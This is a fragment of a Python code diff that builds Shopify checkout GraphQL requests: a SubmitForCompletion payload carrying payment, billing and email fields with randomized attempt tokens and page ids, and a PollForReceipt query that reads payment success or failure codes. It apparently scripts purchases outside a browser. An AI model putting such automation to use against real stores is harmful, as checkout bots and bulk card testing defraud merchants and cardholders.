+                        "prefetchShippingRatesStrategy": None,
+                    },
+                    "merchandise": {
+                        "merchandiseLines": [{
+                            "stableId": stable_id,
+                            "merchandise": {
+                                "productVariantReference": {
+                                    "id": f"gid://shopify/ProductVariantMerchandise/{variant_id}",
+                                    "variantId": f"gid://shopify/ProductVariant/{variant_id}",
+                                    "properties": [],
+                                    "sellingPlanId": None,
+                                    "sellingPlanDigest": None,
+                                },
+                            },
+                            "quantity": {"items": {"value": 1}},
+                            "expectedTotalPrice": {"any": True},
+                            "lineComponentsSource": None,
+                            "lineComponents": [],
+                        }],
+                    },
+                    "payment": {
+                        "totalAmount": {"any": True},
+                        "paymentLines": [{
+                            "paymentMethod": {
+                                "directPaymentMethod": {
+                                    "paymentMethodIdentifier": payment_id,
+                                    "sessionId": sessionid,
+                                    "billingAddress": address,
+                                    "cardSource": None,
+                                },
+                            },
+                            "amount": {"any": True},
+                            "dueAt": None,
+                        }],
+                        "billingAddress": address,
+                    },
+                    "buyerIdentity": {
+                        "buyerIdentity": {
+                            "presentmentCurrency": "USD",
+                            "countryCode": "US",
+                        },
+                        "contactInfoV2": {
+                            "emailOrSms": {"value": email, "emailOrSmsChanged": False},
+                        },
+                        "marketingConsent": [{"email": {"value": email}}],
+                        "shopPayOptInPhone": {"countryCode": "US"},
+                    },
+                    "tip": {"tipLines": []},
+                    "taxes": {
+                        "proposedAllocations": None,
+                        "proposedTotalAmount": {"value": {"amount": "0", "currencyCode": "USD"}},
+                        "proposedTotalIncludedAmount": None,
+                        "proposedMixedStateTotalAmount": None,
+                        "proposedExemptions": [],
+                    },
+                    "note": {"message": None, "customAttributes": []},
+                    "localizationExtension": {"fields": []},
+                    "nonNegotiableTerms": None,
+                    "scriptFingerprint": {
+                        "signature": None, "signatureUuid": None,
+                        "lineItemScriptChanges": [], "paymentScriptChanges": [],
+                        "shippingScriptChanges": [],
+                    },
+                    "optionalDuties": {"buyerRefusesDuties": False},
+                },
+                "attemptToken": f"{token}-{random.random()}",
+                "metafields": [],
+                "analytics": {
+                    "requestUrl": f"{site_url}/checkouts/cn/{token}",
+                    "pageId": random_page_id,
+                },
+            },
+            "operationName": "SubmitForCompletion",
+        }
+
+    def _build_poll_payload(self, receipt_id, session_token):
+        return {
+            "query": "query PollForReceipt($receiptId:ID!,$sessionToken:String!){receipt(receiptId:$receiptId,sessionInput:{sessionToken:$sessionToken}){...ReceiptDetails __typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token redirectUrl orderIdentity{buyerIdentifier id __typename}__typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id action{...on CompletePaymentChallenge{offsiteRedirect url __typename}__typename}__typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated hasOffsitePaymentMethod __typename}__typename}__typename}__typename}",
+            "variables": {"receiptId": receipt_id, "sessionToken": session_token},
+            "operationName": "PollForReceipt",
+        }
